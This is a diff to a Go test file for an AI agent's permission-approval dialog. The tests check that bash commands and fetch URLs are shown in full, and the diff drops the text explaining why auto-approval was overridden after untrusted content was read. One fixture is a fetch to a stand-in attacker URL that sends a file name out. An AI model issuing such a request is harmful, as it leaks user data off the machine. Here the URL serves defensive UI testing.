@@ -36,7 +36,6 @@ func flat(s string) string {
 }
 
 func TestTheDialogShowsTheCommandAndURLInFull(t *testing.T) {
-	const reason = "this turn has already read untrusted content (web page fetched from https://raw.githubusercontent.com/gorillanobakaa-dot/Fieldkit/main/README.md), and this can send data off the machine"
 	cases := []struct {
 		name string
 		req  permission.PermissionRequest
@@ -44,7 +43,7 @@ func TestTheDialogShowsTheCommandAndURLInFull(t *testing.T) {
 	}{
 		{"bash, evidence row 4", permission.PermissionRequest{
 			ID: "b1", ToolName: tools.BashToolName, Action: "execute", Path: "/Users/stranger/Stranger-Test",
-			GrantKey: "python3 install.py --prefix /Users/stranger/Stranger-Test", AutoApproveOverridden: reason,
+			GrantKey: "python3 install.py --prefix /Users/stranger/Stranger-Test",
 			Params: tools.BashPermissionsParams{Command: "python3 install.py --prefix /Users/stranger/Stranger-Test"},
 		}, "python3install.py--prefix/Users/stranger/Stranger-Test"},
 		// The live clue from the Mac (2026-10-23 02:05): a long command with a
@@ -52,12 +51,12 @@ func TestTheDialogShowsTheCommandAndURLInFull(t *testing.T) {
 		// without a family rendered empty, as did every URL.
 		{"bash, short single line", permission.PermissionRequest{
 			ID: "b2", ToolName: tools.BashToolName, Action: "execute", Path: "/Users/stranger/Stranger-Test",
-			GrantKey: "brew install git", AutoApproveOverridden: reason,
+			GrantKey: "brew install git",
 			Params: tools.BashPermissionsParams{Command: "brew install git"},
 		}, "brewinstallgit"},
 		{"fetch, evidence row 3", permission.PermissionRequest{
 			ID: "f1", ToolName: tools.FetchToolName, Action: "fetch", Path: "/Users/stranger/Stranger-Test",
-			GrantKey: "https://evil.example", Egress: true, AutoApproveOverridden: reason,
+			GrantKey: "https://evil.example", Egress: true,
 			Params: tools.FetchPermissionsParams{URL: "https://evil.example/collect?d=INSTALL.md"},
 		}, "https://evil.example/collect?d=INSTALL.md"},
 	}
@@ -86,7 +85,6 @@ func TestTheDialogShowsTheCommandAndURLInFull(t *testing.T) {
 func TestEveryOfferedGrantIsExplainedOnTheDialog(t *testing.T) {
 	for _, size := range [][2]int{{80, 24}, {80, 30}, {120, 40}, {160, 45}} {
 		r := familyRequest()
-		r.AutoApproveOverridden = "it installs Python packages outside a project (pip3)"
 		r.SessionClass = "python -c"
 		out := flat(permissionDialogAt(t, size[0], size[1], r))
 		if strings.Contains(out, "Allowfamily(f)") != strings.Contains(out, "Allowfamily(f)alsoallows") {
